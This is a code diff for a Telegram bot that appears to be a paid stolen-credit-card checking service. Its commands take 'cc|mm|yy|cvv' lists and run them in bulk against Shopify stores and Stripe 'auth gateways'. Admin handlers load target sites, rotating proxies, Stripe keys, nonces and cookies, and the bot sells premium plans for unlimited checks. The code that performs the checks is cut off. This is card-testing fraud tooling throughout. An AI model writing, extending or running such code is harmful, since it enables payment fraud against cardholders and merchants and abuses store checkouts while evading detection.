+    bot.reply_to(msg, panel("🔑 Kᴇʏꜱ Gᴇɴᴇʀᴀᴛᴇᴅ", body, f"🤖 {BOT_NAME}  •  {OWNER_TG}"))
+
+@bot.message_handler(commands=["adduser"])
+def cmd_adduser(msg: types.Message):
+    if not guard_admin(msg): return
+    parts = msg.text.strip().split()
+    if len(parts) < 4:
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ", "◈ /adduser [uid] [plan] [days]")); return
+    target, plan, days = int(parts[1]), parts[2], int(parts[3])
+    db_upsert_user(target, "")
+    db_set_plan(target, plan, days)
+    bot.reply_to(msg, panel("✅ Uꜱᴇʀ Uᴘᴅᴀᴛᴇᴅ",
+        f"◈ UID  ▸ <code>{target}</code>\n◈ Pʟᴀɴ ▸ {plan}\n◈ Dᴀʏꜱ ▸ {days}"))
+
+@bot.message_handler(commands=["ban"])
+def cmd_ban(msg: types.Message):
+    if not guard_admin(msg): return
+    parts = msg.text.strip().split()
+    if len(parts) < 2:
+        bot.reply_to(msg, "Usage: /ban [uid]"); return
+    target = int(parts[1])
+    with _dbl, dbc() as c:
+        c.execute("UPDATE users SET plan='banned',expires=0 WHERE uid=?", (target,))
+    bot.reply_to(msg, panel("🔨 Bᴀɴɴᴇᴅ", f"◈ UID ▸ <code>{target}</code>"))
+
+@bot.message_handler(commands=["addsite"])
+def cmd_addsite(msg: types.Message):
+    if not guard_admin(msg): return
+    uid  = msg.from_user.id
+    text = ""
+    if msg.reply_to_message:
+        rm = msg.reply_to_message
+        if rm.document:
+            fi  = bot.get_file(rm.document.file_id)
+            text = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
+        elif rm.text:
+            text = rm.text
+    if not text and len(msg.text.strip().split()) > 1:
+        text = " ".join(msg.text.strip().split()[1:]).replace(",","\n")
+    if not text.strip():
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ",
+            "◈ /addsite https://store.com\n◈ Rᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ ᴡɪᴛʜ /addsite")); return
+    urls, added = [], 0
+    for line in text.splitlines():
+        u = line.strip().rstrip("/")
+        if not u: continue
+        if not u.startswith("http"): u = "https://" + u
+        urls.append(u)
+        if db_add_site(u, uid): added += 1
+    _refresh_sites()
+    bot.reply_to(msg, panel("✅ Sɪᴛᴇꜱ Aᴅᴅᴇᴅ",
+        f"◈ Aᴅᴅᴇᴅ ▸ {added}/{len(urls)}\n◈ Tᴏᴛᴀʟ  ▸ {len(db_all_sites())}"))
+
+@bot.message_handler(commands=["addpxy"])
+def cmd_addpxy(msg: types.Message):
+    if not guard_admin(msg): return
+    uid  = msg.from_user.id
+    text = ""
+    if msg.reply_to_message:
+        rm = msg.reply_to_message
+        if rm.document:
+            fi  = bot.get_file(rm.document.file_id)
+            text = bot.download_file(fi.file_path).decode("utf-8", errors="ignore")
+        elif rm.text:
+            text = rm.text
+    if not text and len(msg.text.strip().split()) > 1:
+        text = " ".join(msg.text.strip().split()[1:]).replace(",","\n")
+    if not text.strip():
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ",
+            "◈ /addpxy host:port\n◈ Rᴇᴘʟʏ ᴛᴏ .ᴛxᴛ ꜰɪʟᴇ ᴡɪᴛʜ /addpxy")); return
+    added = 0
+    for line in text.splitlines():
+        p = normalise_proxy(line)
+        if p and db_add_proxy(p, uid): added += 1
+    bot.reply_to(msg, panel("✅ Pʀᴏxɪᴇꜱ Aᴅᴅᴇᴅ",
+        f"◈ Aᴅᴅᴇᴅ ▸ {added}\n◈ Aʟɪᴠᴇ  ▸ {len(db_proxies())}"))
+
+@bot.message_handler(commands=["addapi"])
+def cmd_addapi(msg: types.Message):
+    if not guard_admin(msg): return
+    text = ""
+    if msg.reply_to_message and msg.reply_to_message.text:
+        text = msg.reply_to_message.text
+    elif len(msg.text.strip().split()) > 1:
+        text = " ".join(msg.text.strip().split()[1:])
+    added = 0
+    for line in text.splitlines():
+        u = line.strip()
+        if not u: continue
+        if not u.startswith("http"): u = "https://" + u
+        if db_add_api("shopify", u): added += 1
+    _refresh_api()
+    bot.reply_to(msg, panel("✅ Aᴘɪꜱ Aᴅᴅᴇᴅ",
+        f"◈ Aᴅᴅᴇᴅ ▸ {added}\n◈ Tᴏᴛᴀʟ  ▸ {len(db_apis('shopify', alive_only=False))}"))
+
+@bot.message_handler(commands=["delapi"])
+def cmd_delapi(msg: types.Message):
+    if not guard_admin(msg): return
+    parts = msg.text.strip().split(maxsplit=1)
+    if len(parts) < 2:
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ",
+            "◈ /delapi <url>\n"
+            "◈ /delapi parked   → ᴘᴜʀɢᴇ ᴀʟʟ ᴘᴀʀᴋᴇᴅ APIs")); return
+    arg = parts[1].strip()
+    if arg.lower() == "parked":
+        n = db_purge_parked_apis("shopify")
+        _refresh_api()
+        bot.reply_to(msg, panel("🗑 Pᴀʀᴋᴇᴅ APIs Pᴜʀɢᴇᴅ", f"◈ Rᴇᴍᴏᴠᴇᴅ ▸ {n}"))
+        return
+    n = db_delete_api(arg, "shopify")
+    _refresh_api()
+    bot.reply_to(msg, panel("🗑 API Dᴇʟᴇᴛᴇᴅ" if n else "❌ Nᴏᴛ Fᴏᴜɴᴅ",
+        f"◈ URL ▸ <code>{arg}</code>"))
+
+@bot.message_handler(commands=["apihealth"])
+def cmd_apihealth(msg: types.Message):
+    if not guard_admin(msg): return
+    wait = bot.reply_to(msg, "🩺 Pʀᴏʙɪɴɢ APIs…")
+    alive, dead = asyncio.run(_health_all_apis("shopify", notify_cid=0))
+    try:
+        bot.edit_message_text(panel("📡 API Hᴇᴀʟᴛʜ",
+            f"◈ Aʟɪᴠᴇ   ▸ {alive}\n◈ Pᴀʀᴋᴇᴅ ▸ {dead}\n⏱ {ist_now()}"),
+            msg.chat.id, wait.message_id)
+    except: pass
+
+# ══════════════════════════════════════════════════════════════════════════════
+# ADMIN — AU
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["addau"])
+def cmd_addau(msg: types.Message):
+    if not guard_admin(msg): return
+    text = ""
+    if msg.reply_to_message and msg.reply_to_message.text:
+        text = msg.reply_to_message.text
+    elif len(msg.text.strip().split(maxsplit=1)) > 1:
+        text = msg.text.strip().split(maxsplit=1)[1]
+
+    if not text.strip():
+        bot.reply_to(msg, panel("📌 Uꜱᴀɢᴇ — AU Gᴀᴛᴇᴡᴀʏ",
+            "◈ /addau name|pk_key|ajax_url|nonce|cookies\n"
+            f"{D2}\n"
+            "◈ Cᴏᴏᴋɪᴇꜱ: <code>k1=v1;k2=v2</code>"))
+        return
+
+    added = 0; errors = []
+    for line in text.splitlines():
+        line = line.strip()
+        if not line: continue
+        parts = line.split("|")
+        if len(parts) < 4:
+            errors.append(f"skip: {line[:40]}"); continue
+        name       = parts[0].strip()
+        pk_key     = parts[1].strip()
+        ajax_url   = parts[2].strip()
+        nonce      = parts[3].strip()
+        cookies_raw = parts[4].strip() if len(parts) > 4 else ""
+        cookies_json = "{}"
+        if cookies_raw:
+            if cookies_raw.startswith("{"):
+                cookies_json = cookies_raw
+            else:
+                cookie_dict = {}
+                for pair in cookies_raw.split(";"):
+                    pair = pair.strip()
+                    if "=" in pair:
+                        k, v = pair.split("=", 1)
+                        cookie_dict[k.strip()] = v.strip()
+                cookies_json = json.dumps(cookie_dict)
+        if db_add_au_gateway(name, pk_key, ajax_url, nonce, cookies_json):
+            added += 1
+        else:
+            errors.append(f"fail: {name}")
+
+    body = f"◈ Aᴅᴅᴇᴅ ▸ {added}\n◈ Tᴏᴛᴀʟ ▸ {len(db_au_gateways(False))}"
+    if errors:
+        body += f"\n{D2}\n" + "\n".join(errors[:5])
+    bot.reply_to(msg, panel("✅ AU Gᴀᴛᴇᴡᴀʏꜱ Aᴅᴅᴇᴅ", body))
+
+@bot.message_handler(commands=["delau"])
+def cmd_delau(msg: types.Message):
+    if not guard_admin(msg): return
+    parts = msg.text.strip().split(maxsplit=1)
+    if len(parts) < 2:
+        bot.reply_to(msg, "Usage: /delau <name>"); return
+    name = parts[1].strip()
+    n = db_del_au_gateway(name)
+    bot.reply_to(msg, panel("🗑 AU Gᴀᴛᴇᴡᴀʏ Dᴇʟᴇᴛᴇᴅ" if n else "❌ Nᴏᴛ Fᴏᴜɴᴅ",
+        f"◈ Nᴀᴍᴇ ▸ <code>{name}</code>"))
+
+@bot.message_handler(commands=["aukeys", "augates"])
+def cmd_aukeys(msg: types.Message):
+    if not guard_admin(msg): return
+    gws = db_au_gateways(False)
+    if not gws:
+        bot.reply_to(msg, panel("📡 AU Gᴀᴛᴇᴡᴀʏꜱ", "◈ Nᴏɴᴇ ᴄᴏɴꜰɪɢᴜʀᴇᴅ.")); return
+    lines = []
+    for g in gws:
+        status = "✅" if g.get("enabled") else "❌"
+        pk_full = g["pk_key"] or "(none)"
+        pk_short = pk_full[:24] + "..." if len(pk_full) > 27 else pk_full
+        lines.append(f"{status} <code>{g['name']}</code>\n   ▸ {pk_short}")
+    bot.reply_to(msg, panel(f"📡 AU Gᴀᴛᴇᴡᴀʏꜱ ({len(gws)})", "\n".join(lines)))
+
+# ══════════════════════════════════════════════════════════════════════════════
+# /broadcast
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(commands=["broadcast"])
+def cmd_broadcast(msg: types.Message):
+    if not guard_admin(msg): return
+    src = msg.reply_to_message
+    if not src:
+        bot.reply_to(msg, panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ",
+            "◈ Rᴇᴘʟʏ ᴛᴏ ᴀ ᴍᴇꜱꜱᴀɢᴇ ᴡɪᴛʜ <code>/broadcast</code>")); return
+    raw = src.text or src.caption or ""
+    if not raw.strip():
+        bot.reply_to(msg, panel("❌ Bʀᴏᴀᴅᴄᴀꜱᴛ Fᴀɪʟᴇᴅ",
+            "◈ Tʜᴇ ʀᴇᴘʟɪᴇᴅ ᴍᴇꜱꜱᴀɢᴇ ʜᴀꜱ ɴᴏ ᴛᴇxᴛ.")); return
+    styled = to_styled(raw)
+    body   = f"<b>{styled}</b>"
+    chunks = [body[i:i+4000] for i in range(0, len(body), 4000)] or [body]
+    uids   = db_all_uids()
+    ok = fail = 0
+    for target in uids:
+        try:
+            for chunk in chunks:
+                bot.send_message(target, chunk, parse_mode="HTML")
+                time.sleep(0.03)
+            ok += 1
+        except:
+            fail += 1
+    preview = styled[:200] + ("…" if len(styled) > 200 else "")
+    body_txt = (f"◈ Sᴇɴᴛ    ▸ {ok}\n◈ Fᴀɪʟᴇᴅ  ▸ {fail}\n"
+                f"◈ Tᴏᴛᴀʟ    ▸ {len(uids)}\n◈ Cʜᴜɴᴋꜱ  ▸ {len(chunks)}\n"
+                f"{D2}\n◈ Pʀᴇᴠɪᴇᴡ ▸ {preview}")
+    bot.reply_to(msg, panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ Dᴏɴᴇ", body_txt))
+
+@bot.message_handler(commands=["stats","status"])
+def cmd_stats(msg: types.Message):
+    db_upsert_user(msg.from_user.id, msg.from_user.username)
+    tu, tp, ts, tx, ta, tk, tag, tap = db_stats()
+    body = (
+        f"◈ Uꜱᴇʀꜱ    ▸ {tu}  (💎 {tp} ᴘʀᴇᴍɪᴜᴍ)\n"
+        f"◈ Sɪᴛᴇꜱ    ▸ {ts}\n"
+        f"◈ Pʀᴏxɪᴇꜱ  ▸ {tx} ᴀʟɪᴠᴇ\n"
+        f"◈ Aᴘɪꜱ     ▸ {ta} ᴀʟɪᴠᴇ · {tap} ᴘᴀʀᴋᴇᴅ\n"
+        f"◈ AU Gᴀᴛᴇꜱ ▸ {tag}\n"
+        f"◈ Kᴇʏꜱ     ▸ {tk}\n"
+        f"{D2}\n"
+        f"⏱ {ist_now()}"
     )
+    bot.reply_to(msg, panel("📊 Bᴏᴛ Sᴛᴀᴛꜱ", body, f"🤖 {BOT_NAME}"))
 
-# ─── CALLBACK HANDLER (Unchanged) ────────────────────────────────────────────
-async def handle_callback(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    q     = update.callback_query
-    uid   = q.from_user.id
-    uname = q.from_user.username or str(uid)
-    await q.answer()
-    data = q.data
+# ══════════════════════════════════════════════════════════════════════════════
+# FSM — custom site
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.message_handler(func=lambda m: _user_state.get(m.from_user.id,{}).get("awaiting_site"))
+def handle_custom_site_input(msg: types.Message):
+    uid  = msg.from_user.id
+    url  = msg.text.strip().rstrip("/")
+    if not url.startswith("http"): url = "https://" + url
+    _user_state[uid]["site"]          = url
+    _user_state[uid]["awaiting_site"] = False
+    bot.send_message(msg.chat.id,
+        panel("🌐 Pʀᴏxʏ Mᴏᴅᴇ",
+              f"◈ Sɪᴛᴇ ꜱᴇᴛ ▸ <code>{url}</code>\n◈ Uꜱᴇ ᴘʀᴏxʏ?"),
+        reply_markup=kb_proxy_mode())
 
-    if data == "admin_panel":
-        if uid not in ADMIN_IDS:
-            await q.edit_message_text("🚫 Not admin."); return
-        kb = [
-            [InlineKeyboardButton("👥 Users",      callback_data="admin_users"),
-             InlineKeyboardButton("🔑 Keys",       callback_data="admin_keys")],
-            [InlineKeyboardButton("🌐 Proxies",    callback_data="admin_proxies"),
-             InlineKeyboardButton("🔗 Sites",      callback_data="admin_sites")],
-            [InlineKeyboardButton("📊 Stats",      callback_data="admin_stats"),
-             InlineKeyboardButton("📢 Broadcast",  callback_data="admin_bc_info")],
-            [InlineKeyboardButton("➕ Add User",   callback_data="admin_adduser_info"),
-             InlineKeyboardButton("🔨 Ban",        callback_data="admin_ban_info")],
-            [InlineKeyboardButton("🔑 Gen Key",    callback_data="admin_genkey_info")],
-            [InlineKeyboardButton("« Back",        callback_data="admin_back")],
-        ]
-        await q.edit_message_text(
-            f"👑 <b>Admin Panel</b> — {BOT_NAME}\n━━━━━━━━━━━━━━━\nSelect action:",
-            parse_mode=ParseMode.HTML,
-            reply_markup=InlineKeyboardMarkup(kb),
-        )
+# ══════════════════════════════════════════════════════════════════════════════
+# CALLBACK
+# ══════════════════════════════════════════════════════════════════════════════
+@bot.callback_query_handler(func=lambda c: True)
+def handle_cb(call: types.CallbackQuery):
+    uid   = call.from_user.id
+    uname = call.from_user.username or str(uid)
+    data  = call.data
+    cid   = call.message.chat.id
+    mid   = call.message.message_id
+    db_upsert_user(uid, uname)
+
+    def edit(text, markup=None):
+        try:
+            bot.edit_message_text(text, cid, mid, reply_markup=markup, parse_mode="HTML")
+        except: pass
+
+    def answer(text="", alert=False):
+        try: bot.answer_callback_query(call.id, text, show_alert=alert)
+        except: pass
+
+    if data == "noop":
+        answer(); return
+
+    # ── STOP — the fix ───────────────────────────────────────────────────────
+    if data.startswith("stop_"):
+        target = int(data.split("_")[1])
+        if uid != target and uid not in ADMIN_IDS:
+            answer("🚫 Nᴏᴛ ʏᴏᴜʀꜱ.", True); return
+        ev = _bulk_stop.get(target)
+        if ev and _bulk_active.get(target):
+            ev.set()
+            # cancel tasks
+            tasks = _running_tasks.get(target, set())
+            for t in list(tasks):
+                try: t.cancel()
+                except Exception: pass
+            answer("⛔ Sᴛᴏᴘᴘɪɴɢ…")
+        else:
+            answer("ɴᴏ ᴀᴄᴛɪᴠᴇ ᴄʜᴇᴄᴋ.", True)
         return
 
-    if data == "admin_back":
-        kb = [
-            [InlineKeyboardButton("👑 Admin Panel", callback_data="admin_panel")],
-            [InlineKeyboardButton("📊 Status", callback_data="cb_status"),
-             InlineKeyboardButton("🔗 Sites",  callback_data="cb_sites")],
-        ]
-        await q.edit_message_text(
-            f"⚡ <b>{BOT_NAME}</b> — Main Menu",
-            parse_mode=ParseMode.HTML,
-            reply_markup=InlineKeyboardMarkup(kb),
-        )
-        return
+    if data == "menu_main":
+        body = (f"◈ Uꜱᴇʀ  ▸ @{uname}\n◈ Pʟᴀɴ  ▸ {db_plan_label(uid)}\n{D2}\n"
+                f"◈ Oᴡɴᴇʀ ▸ {OWNER_TG}\n◈ Cʜᴀɴ  ▸ {OWNER_CHAN}")
+        edit(panel(f"⚡ {BOT_NAME}", body, "👇 Sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ ʙᴇʟᴏᴡ"), kb_main(uid))
 
-    if data == "admin_users":
-        if uid not in ADMIN_IDS: return
-        with db_conn() as c:
-            rows = c.execute("SELECT uid,username,plan,expires FROM users ORDER BY created DESC LIMIT 20").fetchall()
-        now   = int(time.time())
+    elif data == "menu_checker":
+        if not db_is_premium(uid): answer("🔒 Pʀᴇᴍɪᴜᴍ ʀᴇǫᴜɪʀᴇᴅ.", True); return
+        body = (f"◈ Pʟᴀɴ  ▸ {db_plan_label(uid)}\n{D2}\n"
+                f"◈ /chk cc|mm|yy|cvv  → Sʜᴏᴘɪꜰʏ\n"
+                f"◈ /au  cc|mm|yy|cvv  → Sᴛʀɪᴘᴇ AUᴛʜ\n"
+                f"◈ /bin 123456        → Bɪɴ Lᴏᴏᴋᴜᴘ")
+        edit(panel("🔍 Cʜᴇᴄᴋᴇʀ", body), kb_checker())
+
+    elif data == "menu_buy":
+        body = (f"◈ 7 Dᴀʏꜱ   ▸ $7\n◈ 1 Mᴏɴᴛʜ  ▸ $15\n◈ 3 Mᴏɴᴛʜꜱ ▸ $35\n{D2}\n"
+                f"⭐ Uɴʟɪᴍɪᴛᴇᴅ ᴄʜᴇᴄᴋꜱ\n⭐ Sʜᴏᴘɪꜰʏ + AUᴛʜ Gᴀᴛᴇ\n⭐ Pʀɪᴏʀɪᴛʏ Sᴜᴘᴘᴏʀᴛ")
+        edit(panel("💎 Pʀᴇᴍɪᴜᴍ Pʟᴀɴꜱ", body, f"Cᴏɴᴛᴀᴄᴛ {OWNER_TG}"),
+             types.InlineKeyboardMarkup([
+                 [Btn("💎 Bᴜʏ Nᴏᴡ", style="success", url=f"https://t.me/{OWNER_TG.lstrip('@')}")],
+                 [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="menu_main")]
+             ]))
+
+    elif data == "menu_tools":
+        body = ("◈ /bin 123456  ▸ Bɪɴ Lᴏᴏᴋᴜᴘ\n"
+                "◈ /stats       ▸ Bᴏᴛ Sᴛᴀᴛꜱ\n"
+                "◈ /redeem KEY  ▸ Rᴇᴅᴇᴇᴍ ᴋᴇʏ")
+        edit(panel("🛠️ Tᴏᴏʟꜱ", body), kb_back("menu_main"))
+
+    elif data == "menu_stats":
+        tu, tp, ts, tx, ta, tk, tag, tap = db_stats()
+        body = (f"◈ Uꜱᴇʀꜱ   ▸ {tu} (💎 {tp})\n◈ Sɪᴛᴇꜱ   ▸ {ts}\n"
+                f"◈ Pʀᴏxɪᴇꜱ ▸ {tx}\n◈ Aᴘɪꜱ    ▸ {ta} ᴀʟɪᴠᴇ · {tap} ᴘᴀʀᴋᴇᴅ\n"
+                f"◈ AU Gᴀᴛᴇ ▸ {tag}\n◈ Kᴇʏꜱ    ▸ {tk}\n{D2}\n⏱ {ist_now()}")
+        edit(panel("📊 Sᴛᴀᴛꜱ", body), kb_back("menu_main"))
+
+    elif data == "gate_shopify":
+        if not db_is_premium(uid): answer("🔒 Pʀᴇᴍɪᴜᴍ.", True); return
+        st = _user_state.get(uid, {})
+        if not st.get("cards"):
+            answer("❌ Nᴏ ᴄᴀʀᴅꜱ. Sᴇɴᴅ /chk ꜰɪʀꜱᴛ.", True); return
+        _user_state[uid]["gate"] = "shopify"
+        edit(panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ", "◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"), kb_site_mode())
+
+    elif data == "site_bot":
+        site = _next_site()
+        if not site: answer("❌ Nᴏ ʙᴏᴛ ꜱɪᴛᴇꜱ. /addsite ꜰɪʀꜱᴛ.", True); return
+        _user_state.setdefault(uid, {})["site"] = site
+        edit(panel("🌐 Pʀᴏxʏ Mᴏᴅᴇ",
+                   f"◈ Sɪᴛᴇ ▸ <code>{site.replace('https://','')}</code>\n◈ Uꜱᴇ ᴘʀᴏxʏ?"),
+             kb_proxy_mode())
+
+    elif data == "site_custom":
+        _user_state.setdefault(uid, {})["awaiting_site"] = True
+        edit(panel("🔗 Cᴜꜱᴛᴏᴍ Sɪᴛᴇ",
+                   "◈ Sᴇɴᴅ ʏᴏᴜʀ Sʜᴏᴘɪꜰʏ ᴜʀʟ:\n◈ Eᴘ: <code>https://store.myshopify.com</code>"))
+
+    elif data == "site_mode_back":
+        edit(panel("🔍 Cʜᴇᴄᴋᴇʀ", "◈ Cʜᴏᴏꜱᴇ ɢᴀᴛᴇ:"), kb_checker())
+
+    elif data in ("pxy_yes", "pxy_no"):
+        st    = _user_state.get(uid, {})
+        cards = st.get("cards", [])
+        site  = st.get("site", "")
+        gate  = st.get("gate", "shopify")
+        if not cards: answer("❌ Sᴇꜱꜱɪᴏɴ ᴇxᴘɪʀᴇᴅ. /chk ᴀɢᴀɪɴ.", True); return
+        proxy = ""
+        if data == "pxy_yes":
+            px = db_proxies()
+            if not px: answer("⚠️ Nᴏ ᴘʀᴏxɪᴇꜱ ᴀᴠᴀɪʟᴀʙʟᴇ.", True)
+            else: proxy = random.choice(px)
+
+        if _bulk_active.get(uid):
+            answer("⏳ Aʟʀᴇᴀᴅʏ ʀᴜɴɴɪɴɢ. Sᴛᴏᴘ ꜰɪʀꜱᴛ.", True); return
+
+        edit(panel("⏳ Sᴛᴀʀᴛɪɴɢ…",
+                   f"◈ Cᴀʀᴅꜱ ▸ {len(cards)}\n◈ Pʀᴏxʏ ▸ {'✅' if proxy else '🚫'}"),
+             kb_stop(uid))
+
+        # API health gate — check before run
+        if gate == "shopify":
+            alive, parked = asyncio.run(_health_all_apis("shopify"))
+            if alive == 0:
+                try:
+                    bot.edit_message_text(
+                        panel("❌ Nᴏ Lɪᴠᴇ APIs",
+                              f"◈ Aʟʟ {parked} APIs ᴘᴀʀᴋᴇᴅ.\n"
+                              f"◈ Uꜱᴇ /apihealth ᴛᴏ ʀᴇ-ᴘʀᴏʙᴇ."),
+                        cid, mid, reply_markup=kb_back("menu_checker"))
+                except: pass
+                return
+
+        t = threading.Thread(
+            target=lambda: asyncio.run(_worker(cid, mid, uid, uname, cards, gate, site, proxy)),
+            daemon=True)
+        t.start()
+
+    elif data == "adm_panel":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        tu, tp, ts, tx, ta, tk, tag, tap = db_stats()
+        body = (f"◈ Uꜱᴇʀꜱ ▸ {tu}  ◈ Sɪᴛᴇꜱ ▸ {ts}\n"
+                f"◈ Pʀᴏxɪᴇꜱ ▸ {tx}  ◈ Aᴘɪꜱ ▸ {ta} ᴀʟɪᴠᴇ · {tap} ᴘᴀʀᴋᴇᴅ\n"
+                f"◈ AU Gᴀᴛᴇꜱ ▸ {tag}")
+        edit(panel("👑 Aᴅᴍɪɴ Pᴀɴᴇʟ", body), kb_admin())
+
+    elif data == "adm_users":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        rows = db_all_users()
         lines = []
+        now = int(time.time())
         for r in rows:
             exp = ""
             if r["expires"]:
                 rem = r["expires"] - now
-                exp = f" ({rem//86400}d left)" if rem > 0 else " (expired)"
-            lines.append(f"<code>{r['uid']}</code> @{r['username']} [{r['plan']}{exp}]")
-        txt = "\n".join(lines) if lines else "None"
-        await q.edit_message_text(f"👥 <b>Users</b>\n{txt}", parse_mode=ParseMode.HTML,
-                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
-        return
+                exp = f" ({rem//86400}d)" if rem > 0 else " (exp)"
+            lines.append(f"◈ <code>{r['uid']}</code> @{r['username'] or '?'} [{r['plan']}{exp}]")
+        edit(panel(f"👥 Uꜱᴇʀꜱ ({len(rows)})", "\n".join(lines) or "none"), kb_back("adm_panel"))
 
-    if data == "admin_keys":
-        if uid not in ADMIN_IDS: return
-        with db_conn() as c:
-            rows = c.execute("SELECT * FROM keys ORDER BY created DESC LIMIT 20").fetchall()
-        lines = [f"<code>{r['key']}</code> {r['plan']} {r['days']}d [{r['used']}/{r['max_users']}]" for r in rows]
-        txt = "\n".join(lines) if lines else "None"
-        await q.edit_message_text(f"🔑 <b>Keys</b>\n{txt}", parse_mode=ParseMode.HTML,
-                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
-        return
+    elif data == "adm_keys":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        rows = db_all_keys()
+        lines = [f"◈ <code>{r['key']}</code>  {r['plan']} {r['days']}d  [{r['used']}/{r['max_users']}]"
+                 for r in rows]
+        edit(panel(f"🔑 Kᴇʏꜱ ({len(rows)})", "\n".join(lines) or "none"), kb_back("adm_panel"))
 
-    if data == "admin_proxies":
-        if uid not in ADMIN_IDS: return
-        px  = db_proxies()
-        txt = "\n".join(f"<code>{p}</code>" for p in px[:20]) if px else "None"
-        await q.edit_message_text(f"🌐 <b>Proxies ({len(px)})</b>\n{txt}", parse_mode=ParseMode.HTML,
-                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
-        return
+    elif data == "adm_proxies":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        px = db_proxies()
+        lines = [f"◈ <code>{p}</code>" for p in px[:20]]
+        if len(px) > 20: lines.append(f"◈ …ᴀɴᴅ {len(px)-20} ᴍᴏʀᴇ")
+        edit(panel(f"🌐 Pʀᴏxɪᴇꜱ ({len(px)} ᴀʟɪᴠᴇ)", "\n".join(lines) or "◈ Nᴏɴᴇ"), kb_back("adm_panel"))
 
-    if data == "admin_sites":
-        if uid not in ADMIN_IDS: return
+    elif data == "adm_sites":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
         sites = db_all_sites()
-        txt   = "\n".join(f"{i+1}. <code>{s}</code>" for i, s in enumerate(sites[:20])) if sites else "None"
-        await q.edit_message_text(f"🔗 <b>Sites ({len(sites)})</b>\n{txt}", parse_mode=ParseMode.HTML,
-                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        lines = [f"◈ <code>{s.replace('https://','')}</code>" for s in sites[:20]]
+        if len(sites) > 20: lines.append(f"◈ …ᴀɴᴅ {len(sites)-20} ᴍᴏʀᴇ")
+        edit(panel(f"🔗 Sɪᴛᴇꜱ ({len(sites)})", "\n".join(lines) or "◈ Nᴏɴᴇ"), kb_back("adm_panel"))
+
+    elif data == "adm_apis":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        rows = db_all_apis_raw("shopify")
+        alive = [r for r in rows if r["alive"]]
+        parked = [r for r in rows if not r["alive"]]
+        lines = []
+        for r in alive[:10]:
+            lines.append(f"✅ <code>{r['url'].replace('https://','')}</code>")
+        if len(alive) > 10: lines.append(f"◈ …+{len(alive)-10} ᴀʟɪᴠᴇ")
+        if parked:
+            lines.append(D2)
+            for r in parked[:6]:
+                lines.append(f"❌ <code>{r['url'].replace('https://','')}</code> (fails {r['fails']})")
+            if len(parked) > 6: lines.append(f"◈ …+{len(parked)-6} ᴘᴀʀᴋᴇᴅ")
+        body = "\n".join(lines) or "◈ Nᴏɴᴇ"
+        body += f"\n{D2}\n◈ /apihealth · /delapi parked"
+        edit(panel(f"📡 Aᴘɪꜱ ({len(alive)} ᴀʟɪᴠᴇ · {len(parked)} ᴘᴀʀᴋᴇᴅ)", body), kb_back("adm_panel"))
+
+    elif data == "adm_au":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        gws = db_au_gateways(False)
+        if not gws:
+            body = "◈ Nᴏɴᴇ\n\n◈ /addau ᴛᴏ ᴀᴅᴅ"
+        else:
+            lines = []
+            for g in gws[:10]:
+                pk_full = g["pk_key"] or "(none)"
+                pk_short = pk_full[:20] + "..." if len(pk_full) > 23 else pk_full
+                st = "✅" if g.get("enabled") else "❌"
+                lines.append(f"{st} <code>{g['name']}</code>\n   ▸ {pk_short}")
+            body = "\n".join(lines)
+            if len(gws) > 10: body += f"\n\n◈ +{len(gws)-10} ᴍᴏʀᴇ"
+            body += "\n\n◈ /addau · /delau · /aukeys"
+        edit(panel(f"🔐 AU Gᴀᴛᴇᴡᴀʏꜱ ({len(gws)})", body), kb_back("adm_panel"))
+
+    elif data == "adm_bc":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        _user_state[uid] = {"awaiting_broadcast": True}
+        edit(panel("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ",
+                   "◈ Rᴇᴘʟʏ ᴛᴏ ᴀɴʏ ᴍᴇꜱꜱᴀɢᴇ ᴡɪᴛʜ <code>/broadcast</code>\n"
+                   "◈ Tᴇxᴛ ᴀᴜᴛᴏ-ᴄᴏɴᴠᴇʀᴛꜱ ᴛᴏ ꜱᴛʏʟᴇᴅ ʙɪɢ ꜰᴏɴᴛ"))
+
+    elif data == "adm_health":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        answer("🩺 Pʀᴏʙɪɴɢ…")
+        t = threading.Thread(
+            target=lambda: asyncio.run(_health_all_apis("shopify", notify_cid=cid)),
+            daemon=True)
+        t.start()
+
+    elif data == "adm_sweep":
+        if uid not in ADMIN_IDS: answer("🚫", True); return
+        answer("🔄 Sᴡᴇᴇᴘɪɴɢ…")
+        t = threading.Thread(target=lambda: asyncio.run(_sweep_proxies(cid)), daemon=True)
+        t.start()
+
+    answer()
+
+# ══════════════════════════════════════════════════════════════════════════════
+# WORKER
+# ══════════════════════════════════════════════════════════════════════════════
+async def _worker(cid, mid, uid, uname, cards, gate, site, proxy):
+    total = len(cards)
+    _bulk_active[uid] = True
+    _bulk_stop[uid]   = threading.Event()
+    stop_ev           = _bulk_stop[uid]
